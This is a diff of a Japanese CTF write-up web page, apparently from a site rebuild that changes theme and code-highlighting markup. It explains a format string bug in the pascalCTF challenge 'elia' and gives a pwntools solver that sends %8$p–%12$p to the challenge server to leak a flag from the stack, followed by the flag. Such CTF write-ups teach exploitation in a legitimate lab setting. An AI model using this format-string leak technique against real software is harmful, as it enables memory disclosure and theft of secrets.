+<span class="giallo-l"><span class="z-5 z-i">}</span></span></code></pre>
 <p>FSBが存在しており、かつフラグは読まれてスタックに格納されていることが分かります。<code>%s</code>で読み出そうとするとなんかうまく行かないので<code>%p</code>で0から20番目までの引数を読み出してみたところ、8から12番目に印字可能な数値が続いていました。これを考慮して適当にsolverを書きます。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="python"><span class="giallo-l"><span style="color: #7DCFFF;">from</span><span> pwn</span><span style="color: #7DCFFF;"> import</span><span style="color: #89DDFF;"> *</span></span>
-<span class="giallo-l"><span style="color: #C0CAF5;">file</span><span style="color: #89DDFF;"> = &#39;</span><span style="color: #9ECE6A;">./elia</span><span style="color: #89DDFF;">&#39;</span></span>
-<span class="giallo-l"><span>elf</span><span style="color: #89DDFF;"> =</span><span> context</span><span style="color: #89DDFF;">.</span><span>binary</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> ELF</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">file</span><span style="color: #9ABDF5;">)</span></span>
+<pre class="giallo z-code" ><code data-lang="python"><span class="giallo-l"><span class="z-14">from</span><span> pwn</span><span class="z-14"> import</span><span class="z-15"> *</span></span>
+<span class="giallo-l"><span class="z-25">file</span><span class="z-15"> = &#39;</span><span class="z-20">./elia</span><span class="z-15">&#39;</span></span>
+<span class="giallo-l"><span>elf</span><span class="z-15"> =</span><span> context</span><span class="z-15">.</span><span>binary</span><span class="z-15"> =</span><span class="z-13"> ELF</span><span class="z-18">(</span><span class="z-25">file</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> remote</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">elia.challs.pascalctf.it</span><span style="color: #89DDFF;">&#39;,</span><span style="color: #FF9E64;"> 1339</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvline</span><span style="color: #9ABDF5;">()</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15"> =</span><span class="z-13"> remote</span><span class="z-18">(</span><span class="z-15">&#39;</span><span class="z-20">elia.challs.pascalctf.it</span><span class="z-15">&#39;,</span><span class="z-33"> 1339</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvline</span><span class="z-18">()</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>payload</span><span style="color: #89DDFF;"> = &#39;&#39;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">for</span><span> i</span><span style="color: #BB9AF7;"> in</span><span style="color: #0DB9D7;"> range</span><span style="color: #9ABDF5;">(</span><span style="color: #FF9E64;">8</span><span style="color: #89DDFF;">,</span><span style="color: #FF9E64;"> 13</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">:</span></span>
-<span class="giallo-l"><span>    payload</span><span style="color: #89DDFF;"> +=</span><span style="color: #BB9AF7;"> f</span><span style="color: #9ECE6A;">&#39;%</span><span style="color: #BB9AF7;">{</span><span style="color: #C0CAF5;">i</span><span style="color: #BB9AF7;">}</span><span style="color: #9ECE6A;">$p&#39;</span></span>
+<span class="giallo-l"><span>payload</span><span class="z-15"> = &#39;&#39;</span></span>
+<span class="giallo-l"><span class="z-24">for</span><span> i</span><span class="z-24"> in</span><span class="z-1"> range</span><span class="z-18">(</span><span class="z-33">8</span><span class="z-15">,</span><span class="z-33"> 13</span><span class="z-18">)</span><span class="z-15">:</span></span>
+<span class="giallo-l"><span>    payload</span><span class="z-15"> +=</span><span class="z-24"> f</span><span class="z-20">&#39;%</span><span class="z-24">{</span><span class="z-25">i</span><span class="z-24">}</span><span class="z-20">$p&#39;</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">payload</span><span style="color: #9ABDF5;">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-25">payload</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>flag</span><span style="color: #89DDFF;"> = [</span><span style="color: #0DB9D7;">int</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">i</span><span style="color: #89DDFF;">,</span><span style="color: #FF9E64;"> 16</span><span style="color: #9ABDF5;">)</span><span style="color: #BB9AF7;"> for</span><span> i</span><span style="color: #BB9AF7;"> in</span><span> p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvline</span><span style="color: #9ABDF5;">()</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">decode</span><span style="color: #9ABDF5;">()</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">split</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">0x</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">[</span><span style="color: #FF9E64;">1</span><span style="color: #89DDFF;">:]]</span></span>
-<span class="giallo-l"><span>pascal</span><span style="color: #89DDFF;"> = &#39;&#39;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">for</span><span> i</span><span style="color: #BB9AF7;"> in</span><span> flag</span><span style="color: #89DDFF;">:</span></span>
-<span class="giallo-l"><span>    pascal</span><span style="color: #89DDFF;"> +=</span><span> i</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">to_bytes</span><span style="color: #9ABDF5;">(</span><span style="color: #FF9E64;">8</span><span style="color: #89DDFF;">, &#39;</span><span style="color: #9ECE6A;">little</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">decode</span><span style="color: #9ABDF5;">()</span></span>
+<span class="giallo-l"><span>flag</span><span class="z-15"> = [</span><span class="z-1">int</span><span class="z-18">(</span><span class="z-25">i</span><span class="z-15">,</span><span class="z-33"> 16</span><span class="z-18">)</span><span class="z-24"> for</span><span> i</span><span class="z-24"> in</span><span> p</span><span class="z-15">.</span><span class="z-13">recvline</span><span class="z-18">()</span><span class="z-15">.</span><span class="z-13">decode</span><span class="z-18">()</span><span class="z-15">.</span><span class="z-13">split</span><span class="z-18">(</span><span class="z-15">&#39;</span><span class="z-20">0x</span><span class="z-15">&#39;</span><span class="z-18">)</span><span class="z-15">[</span><span class="z-33">1</span><span class="z-15">:]]</span></span>
+<span class="giallo-l"><span>pascal</span><span class="z-15"> = &#39;&#39;</span></span>
+<span class="giallo-l"><span class="z-24">for</span><span> i</span><span class="z-24"> in</span><span> flag</span><span class="z-15">:</span></span>
+<span class="giallo-l"><span>    pascal</span><span class="z-15"> +=</span><span> i</span><span class="z-15">.</span><span class="z-13">to_bytes</span><span class="z-18">(</span><span class="z-33">8</span><span class="z-15">, &#39;</span><span class="z-20">little</span><span class="z-15">&#39;</span><span class="z-18">)</span><span class="z-15">.</span><span class="z-13">decode</span><span class="z-18">()</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>pascal</span><span style="color: #89DDFF;"> =</span><span> pascal</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">replace</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39;\x00&#39;, &#39;&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">print</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">pascal</span><span style="color: #9ABDF5;">)</span></span>
+<span class="giallo-l"><span>pascal</span><span class="z-15"> =</span><span> pascal</span><span class="z-15">.</span><span class="z-13">replace</span><span class="z-18">(</span><span class="z-15">&#39;\x00&#39;, &#39;&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-1">print</span><span class="z-18">(</span><span class="z-25">pascal</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span></code></pre>
 <p>フラグ: <code>pascalCTF{n0_pr1ntf-vulns-n0_fun@4ll}</code></p>
 <h1 id="zui-hou-ni">最後に</h1>
 <p>CTFは日本時間だと深夜開催(0-5時)。その日は予定があることを忘れており、結局寝ました。</p>
 
+        </section>
+        
+        
+
+        
+            
+            
+            
+
+            
+        
+            
+            
+            
+
+            
+        
+            
+            
+            
+
+            
+        
+            
+            
+            
+
+            
+        
+        </article>
+</main>
+
+<span id="copy-success" class="hidden">
+        コピーしました！
+    </span>
+    <span id="copy-init" class="hidden">
+        コードをクリップボードにコピー
+    </span>
+    <script defer src="https://figaro-san.github.io/js/copyCodeToClipboard.min.js"></script>
+    </div>
+    <footer>
+    <section>
+        <nav class="socials nav-navs">
+        </nav>
+
+        
+        <nav class="nav-navs">
+        </nav>
+
+        <div class="credits">
+            
+
+            <small>
+                
+                Powered by
+                <a rel=""  href="https://www.getzola.org">Zola</a>
+                と
+                <a rel=""  href="https://github.com/welpo/tabi">tabi</a>
+
+                </small>
         </div>
+    </section>
 
-        
-            <div class="pagination">
-                <div class="pagination__title">
-                    <span class="pagination__title-h">Thanks for reading! Read other posts?</span>
-                    <hr />
-                </div>
-                <div class="pagination__buttons">
-                        <span class="button previous">
-                            <a href="https://figaro-san.github.io/picoctf-2025/">
-                                <span class="button__icon">←</span>&nbsp;
-                                <span class="button__text">picoCTF 2025 Writeup</span>
-                            </a>
-                        </span>
-                    
-                    
-                        <span class="button next">
-                            <a href="https://figaro-san.github.io/home-network/">
-                                <span class="button__text">私のおうちネットワーク環境</span>&nbsp;
-                                <span class="button__icon">→</span>
-                            </a>
-                        </span>
-                    </div>
-            </div>
-        
-    </div>
-
-    </div>
-
-    
-    <footer class="footer">
-        <div class="footer__inner">
-                <div class="copyright">
-                        <span>© 
-    2026
- Powered by <a href="https://www.getzola.org/">Zola</a></span>
-                    <span class="copyright-theme">
-                        <span class="copyright-theme-sep">:: </span>
-                        Theme: <a href="https://github.com/pawroman/zola-theme-terminimal/">Terminimal</a> by pawroman
-                    </span>
-                </div>
-            </div>
     </footer>
-    
 
-</div>
+
+    
+    
 </body>
 
 </html>
